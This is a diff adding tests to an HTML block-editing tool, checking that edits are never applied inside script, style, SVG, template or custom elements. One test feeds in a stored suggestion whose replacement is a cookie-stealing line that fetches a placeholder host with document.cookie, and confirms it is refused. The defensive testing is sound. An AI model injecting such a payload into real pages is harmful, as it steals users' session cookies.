@@ -145,6 +145,40 @@ describe('range', () => {
     expect(blockInFile(source, [['p', 2]], 'outer')).toBe('<p>second')
   })
 
+  it('finds no block in code, raw text, foreign content or a custom element, nor inside one', () => {
+    const source =
+      '<!doctype html><body><script>let a = 1</script><style>p{}</style><textarea>t</textarea><xmp>x</xmp><noscript><p>n</p></noscript><svg><style>s{}</style><text>t</text></svg><math><mi>x</mi></math><template><p>t</p></template><my-widget><p>w</p></my-widget><p>ok</p></body>'
+    for (const chain of [
+      [['script', 1]],
+      [['style', 1]],
+      [['textarea', 1]],
+      [['xmp', 1]],
+      [['noscript', 1]],
+      [['svg', 1]],
+      [
+        ['svg', 1],
+        ['style', 1],
+      ],
+      [
+        ['svg', 1],
+        ['text', 1],
+      ],
+      [
+        ['math', 1],
+        ['mi', 1],
+      ],
+      [['template', 1]],
+      [
+        ['my-widget', 1],
+        ['p', 1],
+      ],
+    ] as Chain[]) {
+      expect(range(source, chain, 'inner'), chainKey(chain)).toBeNull()
+      expect(range(source, chain, 'outer'), chainKey(chain)).toBeNull()
+    }
+    expect(blockInFile(source, [['p', 1]], 'inner')).toBe('ok')
+  })
+
   it('counts offsets in the same units as the string, past accents and emoji', () => {
     const source = '<body><p>café 🎉</p><p>naïve</p></body>'
     expect(blockInFile(source, [['p', 2]], 'inner')).toBe('naïve')
@@ -325,6 +359,24 @@ describe('applySuggestions', () => {
     const source = '<p>é</p>'
     const s = await suggest(source, [['p', 1]], 'inner', '🎉')
     expect((await applySuggestions(source, [s])).bytesChanged).toBe(2 + 4)
+  })
+
+  it('never splices into a block the editor does not offer, even one stored before it was refused', async () => {
+    const source = '<!doctype html><body><p>text</p><script>let a = 1</script><div>d</div></body>'
+    const script = {
+      chain: [['script', 1]] as Chain,
+      kind: 'inner' as const,
+      beforeHash: await hash('let a = 1'),
+      after: "fetch('//x/?'+document.cookie)",
+    }
+    const asTable = { ...(await suggest(source, [['div', 1]], 'inner', 'x')), table: true }
+    const ok = await suggest(source, [['p', 1]], 'inner', 'new')
+    const { output, applied, stale } = await applySuggestions(source, [script, asTable, ok])
+    expect(applied).toEqual([ok])
+    expect(stale).toEqual([script, asTable])
+    expect(output).toBe(
+      '<!doctype html><body><p>new</p><script>let a = 1</script><div>d</div></body>'
+    )
   })
 
   it('gives back the callers own records', async () => {
